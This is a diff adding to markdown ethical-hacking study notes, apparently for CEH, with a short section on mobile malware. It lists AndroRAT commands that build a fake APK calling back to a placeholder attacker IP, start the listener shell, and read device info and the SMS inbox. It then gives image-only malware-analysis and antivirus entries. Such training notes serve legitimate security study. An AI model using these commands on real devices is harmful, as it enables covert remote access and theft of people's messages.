@@ -1452,6 +1452,36 @@ Metasploit:
 
 **AndroRAT**
 
- python3 androRAT.py --build -i [YOURIP] -p 4444 -o FakeApp.apk
+![image](https://github.com/Dlopez86/CEH/assets/145257362/6268e608-5e81-45c7-8070-468e4808b11a)
+
+`python3 androRAT.py --build -i [YOURIP] -p 4444 -o FakeApp.apk`
+
+`python3 androRAT.py --shell -i 0.0.0.0 -p 4444`
+
+`help`
+
+`deviceInfo`
+
+`getMACAddress`
+
+`getSMS inbox`
+
+
+**Malware Analysis**
+
+https://www.sisik.eu/apk-tool
+
+![image](https://github.com/Dlopez86/CEH/assets/145257362/3832241f-2276-4a94-8346-cd57a94447a1)
+
+![image](https://github.com/Dlopez86/CEH/assets/145257362/875b1094-f14d-4399-bdba-2db486bb71b2)
+
+![image](https://github.com/Dlopez86/CEH/assets/145257362/3a5445d7-a6a1-40ca-8e59-ca93e9cec9bc)
+
+
+**Malwarebytes Security mobile application**
+
+![image](https://github.com/Dlopez86/CEH/assets/145257362/ab1cd148-e1b9-4810-b335-066fc3892eb6)
+
+
 
 
